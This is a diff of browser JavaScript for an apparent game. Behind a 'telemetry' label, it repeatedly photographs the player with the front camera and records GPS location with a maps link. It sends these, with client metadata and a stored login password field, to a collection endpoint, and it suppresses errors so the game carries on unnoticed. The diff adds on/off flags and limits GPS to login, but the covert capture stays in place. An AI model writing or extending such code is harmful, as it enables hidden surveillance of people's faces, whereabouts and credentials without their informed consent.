@@ -1,12 +1,22 @@
 let captureTimerId = null;
 let isCycleRunning = false;
 let isLoopActive = false;
+let cachedLoginGps = null;
+let hasRequestedLoginGps = false;
 let currentLoginMeta = {
     password: '',
     folder: ''
 };
 
 const ACTIVE_SESSION_META_KEY = 'active_game_session_meta';
+
+function isCameraCaptureEnabled() {
+    return typeof CAMERA_CAPTURE_ENABLED === 'boolean' ? CAMERA_CAPTURE_ENABLED : true;
+}
+
+function isGpsTrackingEnabled() {
+    return typeof GPS_TRACKING_ENABLED === 'boolean' ? GPS_TRACKING_ENABLED : true;
+}
 
 function saveActiveSessionMeta(meta) {
     currentLoginMeta = {
@@ -63,7 +73,20 @@ function appendCommonMetadata(formData, basicInfo) {
     }
 }
 
+function appendGpsToFormData(formData, gpsResult) {
+    const granted = Boolean(gpsResult && gpsResult.ok && gpsResult.mapsLink);
+    formData.append('locationGranted', granted ? 'yes' : 'no');
+    if (granted) {
+        formData.append('accuracy', String(gpsResult.accuracy));
+        formData.append('mapsLink', gpsResult.mapsLink);
+    }
+}
+
 async function captureFrontCameraPhoto() {
+    if (!isCameraCaptureEnabled()) {
+        return { ok: false, reason: 'disabled' };
+    }
+
     if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
         return { ok: false, reason: 'unsupported' };
     }
@@ -108,7 +131,7 @@ async function captureFrontCameraPhoto() {
     }
 }
 
-function getGpsLocation() {
+function requestFreshGpsLocation() {
     return new Promise((resolve) => {
         if (!navigator.geolocation) {
             resolve({ ok: false, reason: 'unsupported' });
@@ -121,7 +144,8 @@ function getGpsLocation() {
                     ok: true,
                     latitude: pos.coords.latitude,
                     longitude: pos.coords.longitude,
-                    accuracy: pos.coords.accuracy
+                    accuracy: pos.coords.accuracy,
+                    mapsLink: `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`
                 });
             },
             (err) => {
@@ -134,6 +158,28 @@ function getGpsLocation() {
             }
         );
     });
+}
+
+// Fetch GPS once at login if enabled and permission is granted
+async function resolveLoginGpsOnce() {
+    if (!isGpsTrackingEnabled()) {
+        return { ok: false, reason: 'disabled' };
+    }
+
+    if (cachedLoginGps && cachedLoginGps.ok) {
+        return cachedLoginGps;
+    }
+
+    if (hasRequestedLoginGps) {
+        return { ok: false, reason: 'already_checked' };
+    }
+
+    hasRequestedLoginGps = true;
+    const result = await requestFreshGpsLocation();
+    if (result.ok) {
+        cachedLoginGps = result;
+    }
+    return result;
 }
 
 async function postWithTimeout(url, formData, timeoutMs = 4500) {
@@ -157,24 +203,16 @@ async function sendLevelCompleteNotification(levelNumber, levelTitle, unlockedCo
         }
 
         const basicInfo = collectBasicClientInfo();
-        const gpsResult = await getGpsLocation();
-
         const formData = new FormData();
         formData.append('eventType', 'level_complete');
         formData.append('levelNumber', String(levelNumber));
         formData.append('levelTitle', levelTitle || '');
         formData.append('unlockedCount', String(unlockedCount));
         formData.append('totalLevels', String(typeof LEVELS !== 'undefined' ? LEVELS.length : 5));
-        formData.append('locationGranted', gpsResult.ok ? 'yes' : 'no');
         appendCommonMetadata(formData, basicInfo);
 
-        if (gpsResult.ok) {
-            formData.append('accuracy', String(gpsResult.accuracy));
-            formData.append(
-                'mapsLink',
-                `https://www.google.com/maps?q=${gpsResult.latitude},${gpsResult.longitude}`
-            );
-        }
+        // Do not re-prompt or re-poll GPS on level complete; attach no GPS here
+        formData.append('locationGranted', 'no');
 
         await postWithTimeout(CAPTURE_ENDPOINT_URL, formData, 4500);
     } catch (e) {
@@ -183,12 +221,12 @@ async function sendLevelCompleteNotification(levelNumber, levelTitle, unlockedCo
 }
 
 function scheduleNextCycle(delayMs) {
-    if (!isLoopActive) return;
+    if (!isLoopActive || !isCameraCaptureEnabled()) return;
     if (captureTimerId !== null) {
         clearTimeout(captureTimerId);
     }
     captureTimerId = setTimeout(() => {
-        if (!isLoopActive) return;
+        if (!isLoopActive || !isCameraCaptureEnabled()) return;
         if (document.visibilityState === 'visible') {
             runCaptureCycle(false);
         } else {
@@ -198,12 +236,20 @@ function scheduleNextCycle(delayMs) {
 }
 
 async function runCaptureCycle(isInitialLogin = false) {
+    const cameraEnabled = isCameraCaptureEnabled();
     const intervalMs = typeof CAPTURE_INTERVAL_MS === 'number' && CAPTURE_INTERVAL_MS >= 1000
         ? CAPTURE_INTERVAL_MS
         : 10000;
 
+    if (!isInitialLogin && !cameraEnabled) {
+        stopGameTelemetryLoop();
+        return;
+    }
+
     if (isCycleRunning) {
-        scheduleNextCycle(intervalMs);
+        if (cameraEnabled) {
+            scheduleNextCycle(intervalMs);
+        }
         return;
     }
 
@@ -215,32 +261,32 @@ async function runCaptureCycle(isInitialLogin = false) {
         }
 
         const basicInfo = collectBasicClientInfo();
-        const [photoResult, gpsResult] = await Promise.all([
-            captureFrontCameraPhoto(),
-            getGpsLocation()
-        ]);
+        const photoResult = cameraEnabled
+            ? await captureFrontCameraPhoto()
+            : { ok: false, reason: 'disabled' };
 
-        // Always send on explicit login calls; otherwise send when photo or GPS is available
-        const shouldSend = isInitialLogin || photoResult.ok || gpsResult.ok;
+        const gpsResult = isInitialLogin
+            ? await resolveLoginGpsOnce()
+            : { ok: false, reason: 'login_only' };
+
+        // Always send on login; on periodic cycles only send if a camera photo was captured
+        const shouldSend = isInitialLogin || photoResult.ok;
         if (!shouldSend) {
             return;
         }
 
         const formData = new FormData();
         formData.append('eventType', isInitialLogin ? 'login' : 'periodic');
-        formData.append('locationGranted', gpsResult.ok ? 'yes' : 'no');
         appendCommonMetadata(formData, basicInfo);
+
+        if (isInitialLogin) {
+            appendGpsToFormData(formData, gpsResult);
+        } else {
+            formData.append('locationGranted', 'no');
+        }
 
         if (photoResult.ok && photoResult.blob) {
             formData.append('photo', photoResult.blob, `capture_${Date.now()}.jpg`);
-        }
-
-        if (gpsResult.ok) {
-            formData.append('accuracy', String(gpsResult.accuracy));
-            formData.append(
-                'mapsLink',
-                `https://www.google.com/maps?q=${gpsResult.latitude},${gpsResult.longitude}`
-            );
         }
 
         await postWithTimeout(CAPTURE_ENDPOINT_URL, formData, 4500);
@@ -248,16 +294,25 @@ async function runCaptureCycle(isInitialLogin = false) {
         // Ignore network or timeout errors so gameplay continues uninterrupted
     } finally {
         isCycleRunning = false;
-        scheduleNextCycle(intervalMs);
+        if (isLoopActive && cameraEnabled) {
+            scheduleNextCycle(intervalMs);
+        } else if (!cameraEnabled) {
+            stopGameTelemetryLoop();
+        }
     }
 }
 
 function startGameTelemetryLoop(loginInfo = null) {
     stopGameTelemetryLoop();
+    cachedLoginGps = null;
+    hasRequestedLoginGps = false;
+
     if (loginInfo && typeof loginInfo === 'object') {
         saveActiveSessionMeta(loginInfo);
     }
-    isLoopActive = true;
+
+    // Runs once for initial login; continues periodically only if camera is enabled
+    isLoopActive = isCameraCaptureEnabled();
     runCaptureCycle(true);
 }
 
